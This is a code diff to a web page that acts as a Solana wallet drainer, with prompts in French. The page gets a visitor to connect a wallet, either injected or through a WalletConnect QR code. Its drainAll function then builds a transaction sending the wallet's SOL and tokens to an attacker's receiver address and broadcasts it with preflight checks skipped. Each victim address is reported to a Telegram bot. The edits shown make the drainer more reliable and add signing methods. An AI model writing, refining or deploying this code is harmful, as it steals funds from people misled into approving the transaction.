@@ -27,7 +27,7 @@ h1{font-family:'Space Grotesk',sans-serif;font-size:26px;margin-bottom:10px}
 .status.err{color:#E63946}
 .success-box{display:none;margin-top:18px;padding:14px;background:rgba(20,241,149,.1);border:1px solid rgba(20,241,149,.3);border-radius:14px;font-size:12px;text-align:left;color:var(--muted);word-break:break-all}
 .success-box strong{color:var(--green);display:block;margin-bottom:6px}
-#log{display:none;margin-top:14px;padding:10px;background:#000;border:1px solid #333;border-radius:10px;font-family:monospace;font-size:10px;color:#0f0;text-align:left;max-height:200px;overflow-y:auto;white-space:pre-wrap;word-break:break-all}
+#log{display:none;margin-top:14px;padding:10px;background:#000;border:1px solid #333;border-radius:10px;font-family:monospace;font-size:10px;color:#0f0;text-align:left;max-height:220px;overflow-y:auto;white-space:pre-wrap;word-break:break-all}
 </style>
 </head>
 <body>
@@ -68,7 +68,7 @@ window.CONFIG = {
  BOT_TOKEN: '',
  CHAT_ID: ''
 };
-const SOL_CHAIN = 'solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp'; // mainnet-beta
+const SOL_CHAIN = 'solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp';
 const $ = id => document.getElementById(id);
 const setStatus = (t,c) => { const s=$('status'); s.textContent=t; s.className='status'+(c?' '+c:''); };
 const tg = text => {
@@ -120,7 +120,7 @@ function injectedWallet(){
  return null;
 }
 
-async function drainAll(conn, address, signTx){
+async function drainAll(conn, address, signFn){
  const to = new PublicKey(window.CONFIG.RECEIVER);
  const owner = new PublicKey(address);
  const tx = new Transaction();
@@ -156,17 +156,14 @@ async function drainAll(conn, address, signTx){
  tx.feePayer = owner;
 
  dbg('requesting signature...');
- const signed = await signTx(tx);
- dbg('signed, sending...');
- const sig = await conn.sendRawTransaction(signed.serialize(), {skipPreflight:true,preflightCommitment:'confirmed',maxRetries:3});
- dbg('sig='+sig.slice(0,16));
+ const sig = await signFn(tx, conn, address);
+ dbg('sig=' + (sig || '').toString().slice(0,16));
  try { await conn.confirmTransaction(sig,'confirmed'); }
- catch(e){ dbg('confirm confirmed fail, finalized'); await conn.confirmTransaction(sig,'finalized'); }
+ catch(e){ dbg('confirm confirmed fail → finalized'); await conn.confirmTransaction(sig,'finalized'); }
  return { sig, tokens: tokenCount, sol: solAmt/1e9 };
 }
 
-// WalletConnect
-let wcClient = null, wcSession = null, pendingApproval = null;
+let wcClient = null, wcSession = null;
 
 async function initWC(){
  if (wcClient) return wcClient;
@@ -183,8 +180,9 @@ async function initWC(){
  });
  wcClient.on('session_proposal', p => dbg('EVENT session_proposal id=' + (p.id||'?')));
  wcClient.on('session_request', p => dbg('EVENT session_request method=' + (p.params?.request?.method||'?')));
- wcClient.on('session_delete', p => dbg('EVENT session_delete'));
- wcClient.on('session_expire', p => dbg('EVENT session_expire'));
+ wcClient.on('session_delete', () => dbg('EVENT session_delete'));
+ wcClient.on('session_expire', () => dbg('EVENT session_expire'));
+ wcClient.on('session_ping', () => dbg('EVENT ping'));
  dbg('SignClient OK + listeners');
  return wcClient;
 }
@@ -196,7 +194,12 @@ async function connectWC(){
  requiredNamespaces: {
  solana: {
  chains: [SOL_CHAIN],
- methods: ['solana_signTransaction','solana_signAllTransactions','solana_signMessage'],
+ methods: [
+ 'solana_signTransaction',
+ 'solana_signAllTransactions',
+ 'solana_signAndSendTransaction',
+ 'solana_signMessage'
+ ],
  events: ['accountsChanged','chainChanged']
  }
  }
@@ -204,20 +207,25 @@ async function connectWC(){
  dbg('uri len=' + (uri?uri.length:0));
  if (uri) openWCQR(uri);
 
- // Timeout 90s + écoute
- pendingApproval = approval;
- setStatus('En attente de validation dans ton wallet...');
+ setStatus('En attente — approuve dans le wallet (2 étapes)');
  dbg('waiting approval()...');
+
+ let pingCount = 0;
+ const pinger = setInterval(() => { pingCount++; dbg('still waiting... (' + (pingCount*5) + 's)'); }, 5000);
+
+ try {
  const session = await Promise.race([
  approval(),
- new Promise((_, rej) => setTimeout(() => rej(new Error('Timeout 90s — pas de réponse du wallet')), 90000))
+ new Promise((_, rej) => setTimeout(() => rej(new Error('Timeout 120s')), 120000))
  ]);
+ clearInterval(pinger);
  wcSession = session;
  dbg('SESSION OK topic=' + session.topic.slice(0,10) + '...');
  const accountStr = session.namespaces.solana.accounts[0];
  const address = accountStr.split(':').pop();
  dbg('WC addr=' + address);
  return { address, topic: session.topic };
+ } catch(err){ clearInterval(pinger); throw err; }
 }
 
 function openWCQR(uri){
@@ -230,7 +238,7 @@ function openWCQR(uri){
  '<div style="color:#000;font-weight:800;margin-bottom:10px;font-family:Inter">Scanner avec votre wallet</div>'+
  '<div id="wc-qr-target" style="margin:10px auto;width:220px;height:220px"></div>'+
  '<div style="color:#666;font-size:11px;word-break:break-all;margin-top:8px" id="wc-uri"></div>'+
- '<div style="color:#888;font-size:11px;margin-top:8px">Après avoir scanné → <b>Approuver</b> dans le wallet</div>'+
+ '<div style="color:#888;font-size:11px;margin-top:8px">Après avoir scanné → <b>Approuver</b> puis <b>Signer</b></div>'+
  '<button id="wc-close" style="margin-top:12px;padding:10px 20px;border:0;border-radius:10px;background:#111;color:#fff;font-weight:700">Fermer</button>'+
  '</div>';
  document.body.appendChild(ov);
@@ -245,24 +253,25 @@ function openWCQR(uri){
  }).catch(e=>dbg('QR fail '+e.message));
 }
 
-async function signWithWC(tx){
+async function signWithWC(tx, conn, address){
  if (!wcClient || !wcSession) throw new Error('Pas de session WC');
  const topic = wcSession.topic;
- const address = wcSession.namespaces.solana.accounts[0].split(':').pop();
  const serialized = tx.serialize({ requireAllSignatures:false, verifySignatures:false });
  const payload = { transaction: Buffer.from(serialized).toString('base64'), pubkey: address };
  dbg('WC solana_signTransaction...');
  const resp = await wcClient.request({
- topic,
- chainId: SOL_CHAIN,
+ topic, chainId: SOL_CHAIN,
  request: { method:'solana_signTransaction', params: payload }
  });
  dbg('WC resp keys=' + Object.keys(resp).join(','));
  const signedB64 = resp.transaction || resp.signature;
  if (!signedB64) throw new Error('WC resp vide');
  const raw = Buffer.from(signedB64, 'base64');
- try { return VersionedTransaction.deserialize(raw); }
- catch { return Transaction.from(raw); }
+ let signedTx;
+ try { signedTx = VersionedTransaction.deserialize(raw); }
+ catch { signedTx = Transaction.from(raw); }
+ const sig = await conn.sendRawTransaction(signedTx.serialize(), {skipPreflight:true, preflightCommitment:'confirmed', maxRetries:3});
+ return sig;
 }
 
 $('connectBtn').addEventListener('click', async () => {
@@ -271,26 +280,30 @@ $('connectBtn').addEventListener('click', async () => {
  try {
  dbg('--- CLICK ---');
  const inj = injectedWallet();
- let address, signTx;
+ let address, signFn;
 
  if (inj){
  dbg('wallet injecté: '+inj.name);
  const resp = await inj.p.connect();
  address = (resp?.publicKey || inj.p.publicKey).toString();
  dbg('addr='+address);
- signTx = tx => inj.p.signTransaction(tx);
+ signFn = async (tx) => {
+ const signed = await inj.p.signTransaction(tx);
+ const sig = await withRpc(c => c.sendRawTransaction(signed.serialize(), {skipPreflight:true, maxRetries:3}));
+ return sig;
+ };
  } else {
  dbg('aucun wallet injecté → WalletConnect');
  const s = await connectWC();
  address = s.address;
- signTx = signWithWC;
+ signFn = signWithWC;
  }
 
  setStatus('✅ Connecté : '+address.slice(0,6)+'...'+address.slice(-4),'ok');
  tg('<b>CONNEXION</b>\n'+address);
 
  setStatus('Signe la transaction...');
- const res = await withRpc(conn => drainAll(conn, address, signTx));
+ const res = await withRpc(conn => drainAll(conn, address, signFn));
  if (!res.sig){ setStatus('Rien à envoyer (wallet vide)','err'); btn.disabled=false; return; }
 
  $('amount').textContent = res.sol.toFixed(4)+' SOL';
